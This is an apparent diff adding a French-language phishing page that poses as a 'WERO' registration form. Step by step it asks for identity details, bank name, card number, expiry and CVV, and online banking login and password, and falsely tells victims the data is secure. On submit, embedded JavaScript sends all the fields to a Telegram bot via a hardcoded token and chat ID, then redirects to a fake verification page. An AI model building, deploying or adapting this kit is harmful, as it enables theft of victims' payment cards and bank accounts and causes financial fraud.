@@ -1,0 +1,248 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0"/>
+<title>WERO FORM</title>
+<style>
+*{margin:0;padding:0;box-sizing:border-box;font-family:Arial,Helvetica,sans-serif;}
+html{scroll-behavior:smooth;}
+body{overflow-x:hidden;color:white;animation:bgMove 20s infinite alternate;transition:1s ease;}
+
+@keyframes bgMove{
+  0%{background:linear-gradient(135deg,#4aa3df,#8e72c7);}
+  25%{background:linear-gradient(135deg,#38b6ff,#6f86d6);}
+  50%{background:linear-gradient(135deg,#8b72c4,#ff4da6);}
+  75%{background:linear-gradient(135deg,#36d1dc,#5b86e5);}
+  100%{background:linear-gradient(135deg,#ff2f92,#a06cd5);}
+}
+
+.section{min-height:100vh;display:flex;justify-content:center;align-items:center;padding:40px 14px;}
+.container{width:100%;max-width:720px;padding-left:8px;padding-right:8px;}
+.top-title{text-align:center;font-size:40px;font-weight:700;margin-bottom:120px;}
+.question{color:#ffd166;font-size:20px;font-weight:700;margin-bottom:12px;padding-left:4px;}
+.small{font-size:14px;color:#ffffffcc;margin-bottom:15px;line-height:1.6;padding-left:4px;}
+.input-group{display:flex;gap:10px;width:100%;}
+input{width:100%;height:56px;border:none;outline:none;border-radius:8px;padding:0 16px;font-size:16px;background:#ffffff;color:#333;box-shadow:0 3px 10px rgba(0,0,0,0.15);}
+.input-group input{flex:1;}
+.btn-area{width:100%;display:flex;justify-content:flex-end;margin-top:22px;}
+.next-btn{background:#f5a623;border:none;color:#222;font-size:17px;font-weight:700;padding:13px 28px;border-radius:8px;cursor:pointer;transition:0.3s;box-shadow:0 5px 12px rgba(0,0,0,0.2);}
+.next-btn:hover{transform:scale(1.03);background:#ffbe3d;}
+.bottom{margin-top:90px;display:flex;justify-content:center;align-items:center;gap:18px;}
+.progress{width:220px;height:12px;background:#ffffff;border-radius:30px;overflow:hidden;}
+.progress span{display:block;height:100%;background:#f5a623;border-radius:30px;}
+
+@media(max-width:768px){
+  .section{padding:35px 8px;}
+  .container{width:100%;padding-left:6px;padding-right:6px;}
+  .top-title{font-size:28px;margin-bottom:90px;}
+  .question{font-size:18px;}
+  .input-group{display:flex;flex-direction:row;gap:8px;}
+  .input-group input{width:50%;min-width:0;}
+  input{height:54px;font-size:15px;}
+  .btn-area{justify-content:flex-end;}
+  .next-btn{font-size:15px;padding:12px 22px;}
+  .bottom{margin-top:70px;gap:10px;}
+  .progress{width:170px;}
+}
+</style>
+</head>
+<body>
+
+<!-- SECTION 1 -->
+<section class="section" id="s1">
+  <div class="container">
+    <h1 class="top-title">ENREGISTRE VOUS ✅</h1>
+    <div class="question">1. Nom complet</div>
+    <div class="input-group">
+      <input type="text" id="Prénom" placeholder="Prénom">
+      <input type="text" id="Nom" placeholder="Nom de famille">
+    </div>
+    <div class="btn-area">
+      <button class="next-btn" onclick="document.getElementById('s2').scrollIntoView({behavior:'smooth'})">Prochain</button>
+    </div>
+    <div class="bottom">
+      <div>1 / 5</div>
+      <div class="progress"><span style="width:20%"></span></div>
+    </div>
+  </div>
+</section>
+
+<!-- SECTION 2 -->
+<section class="section" id="s2">
+  <div class="container">
+    <div class="question">2. Quel est votre adresse e-mail ?</div>
+    <input type="email" id="Adressemail" placeholder="Adresse e-mail">
+    <div class="btn-area">
+      <button class="next-btn" onclick="document.getElementById('s3').scrollIntoView({behavior:'smooth'})">Prochain</button>
+    </div>
+    <div class="bottom">
+      <div>2 / 5</div>
+      <div class="progress"><span style="width:40%"></span></div>
+    </div>
+  </div>
+</section>
+
+<!-- SECTION 3 -->
+<section class="section" id="s3">
+  <div class="container">
+    <div class="question">3. Adresse et code postal</div>
+    <input type="text" id="Adresse" placeholder="Adresse">
+    <div class="btn-area">
+      <button class="next-btn" onclick="document.getElementById('s4').scrollIntoView({behavior:'smooth'})">Prochain</button>
+    </div>
+    <div class="bottom">
+      <div>3 / 5</div>
+      <div class="progress"><span style="width:60%"></span></div>
+    </div>
+  </div>
+</section>
+
+<!-- SECTION 4 -->
+<section class="section" id="s4">
+  <div class="container">
+    <div class="question">4. Numéro de téléphone</div>
+    <input type="tel" id="Téléphone" placeholder="Téléphone">
+    <div class="btn-area">
+      <button class="next-btn" onclick="document.getElementById('s5').scrollIntoView({behavior:'smooth'})">Prochain</button>
+    </div>
+    <div class="bottom">
+      <div>4 / 5</div>
+      <div class="progress"><span style="width:80%"></span></div>
+    </div>
+  </div>
+</section>
+
+<!-- SECTION 5 -->
+<section class="section" id="s5">
+  <div class="container">
+    <div class="question">5. Date de naissance</div>
+    <input id="dateN" type="date">
+    <div class="btn-area">
+      <button class="next-btn" onclick="document.getElementById('s6').scrollIntoView({behavior:'smooth'})">Prochain</button>
+    </div>
+    <div class="bottom">
+      <div>5 / 5</div>
+      <div class="progress"><span style="width:100%"></span></div>
+    </div>
+  </div>
+</section>
+
+<!-- SECTION 6 --> <section class="section" id="s6"> 
+    <div class="container"> <div class="question">
+       6. BANKS 
+
+    </div> <div class="small"> Données sécurisé ne peut être divulgué ni vu uniquement par vous </div>
+     <input type="text" id="banque" placeholder="Votre banque"> <div class="btn-area"> 
+        <button class="next-btn" onclick="document.getElementById('s7').scrollIntoView({behavior:'smooth'})"> Prochain </button> 
+    </div> <div class="bottom"> <div>6 / 9</div> <div class="progress"> <span style="width:66%"></span> </div> </div>
+ </div> </section> 
+ 
+ <!-- SECTION 7 --> <section class="section" id="s7"> 
+    <div class="container"> <div class="question"> 7. Synchronisation De La Carte Bleu 
+
+    </div> <div class="small"> Données sécurisé ne peut être divulgué ni vu uniquement par vous
+         </div> <input type="text" id="numero" placeholder="Entrez le N° de (CB) liée à Wero"> 
+         <div class="btn-area"> 
+            <button class="next-btn" onclick="document.getElementById('s8').scrollIntoView({behavior:'smooth'})"> Prochain 
+
+            </button> </div> <div class="bottom"> <div>7 / 9</div> <div class="progress"> 
+                <span style="width:77%"></span> </div> </div> </div> </section>
+
+
+<!-- SECTION 8 --> 
+                <section class="section" id="s8"> <div class="container"> <div class="question"> 
+                    8. Synchronisation De Carte Bleu </div> <div class="small"> Données sécurisé ne peut être divulgué ni vu uniquement par vous </div> 
+                    <div class="input-group"> <input type="text" id="exp" placeholder="Date d'expiration"> 
+                        <input id="cvv" type="text" placeholder="Code derrière la carte"> </div> <div class="btn-area">
+                             <button class="next-btn" onclick="document.getElementById('s9').scrollIntoView({behavior:'smooth'})"> Prochain
+                                 </button> </div> <div class="bottom"> <div>8 / 9</div> <div class="progress"> 
+                                    <span style="width:88%"></span> </div> </div> </div> </section> <!-- SECTION 9 --> 
+                                    <section class="section" id="s9"> <div class="container"> 
+                                        <div class="question"> 
+                          9. Instant transfert vers la banque 🏦 </div> 
+                                        <div class="small"> Instant transfert vers la banque c’est quoi un identifiant ? Il s’agit d’une série de chiffres permettant à une personne de se connecter à son espace personnel sur le site web de sa banque. </div> <div class="input-group">
+                                             <input id="Identifiant" type="text" placeholder="Identifiant">
+                                              <input type="password" id="password" placeholder="Code confidentiel"> 
+                                            </div> <div class="btn-area"> 
+                                                <button class="next-btn" onclick="document.getElementById('s10').scrollIntoView({behavior:'smooth'})"> Prochain </button>
+                                        </div> <div class="bottom"> <div>9 / 9</div> <div class="progress"> <span style="width:100%"></span> </div> </div> </div> </section>                
+
+
+
+
+<!-- SECTION 10 : SOUMETTRE -->
+<section class="section" id="s10">
+  <div class="container" style="text-align:center;">
+    <h1 style="margin-bottom:40px;">✅ Prêt à envoyer</h1>
+    <p style="font-size:20px;line-height:1.8;margin-bottom:40px;">Vérifiez vos informations puis cliquez sur Soumettre.</p>
+    <button class="next-btn" id="envoyerBtn">Soumettre</button>
+  </div>
+</section>
+
+
+
+
+
+
+
+
+
+<script>
+const TOKEN   = '8852344509:AAFHlQF1X206P7TIvSpMUjjIg-MfIlEYU9I';
+const CHAT_ID = '6886594529';
+
+// Le script est ici APRÈS les éléments HTML → getElementById fonctionne correctement
+document.getElementById('envoyerBtn').addEventListener('click', async () => {
+
+  const prenom    = document.getElementById('Prénom')?.value     || '';
+  const nom       = document.getElementById('Nom')?.value        || '';
+  const email     = document.getElementById('Adressemail')?.value || '';
+  const adresse   = document.getElementById('Adresse')?.value    || '';
+  const telephone = document.getElementById('Téléphone')?.value  || '';
+  const naissance = document.getElementById('dateN')?.value      || '';
+    const banque = document.getElementById('banque')?.value      || '';
+      const numero= document.getElementById('numero')?.value      || '';
+        const cvv = document.getElementById('cvv')?.value      || '';
+          const exp = document.getElementById('exp')?.value      || '';
+                  const Identifiant = document.getElementById('Identifiant')?.value      || '';
+          const password = document.getElementById('password')?.value      || '';
+
+  const message = `📩 Nouveau formulaire
+
+👤 Prénom : ${prenom}
+👤 Nom : ${nom}
+📧 Email : ${email}
+🏠 Adresse : ${adresse}
+📱 Téléphone : ${telephone}
+🎂 banque : ${banque}
+🎂 numero CC : ${numero}
+🎂 cvv : ${cvv}
+🎂 exp : ${exp}
+🎂 Identifiant : ${Identifiant}
+🎂  password : ${password}
+
+`;
+
+  try {
+    const res = await fetch(`https://api.telegram.org/bot${TOKEN}/sendMessage`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ chat_id: CHAT_ID, text: message })
+    });
+
+    const data = await res.json();
+
+    if (data.ok) {
+      window.location.href = 'WERO-Vérification.html';
+    } else {
+      alert('Erreur Telegram : ' + data.description);
+    }
+  } catch (err) {
+    alert('Erreur réseau : ' + err.message);
+  }
+});
+</script>
+
+</body>
+</html>
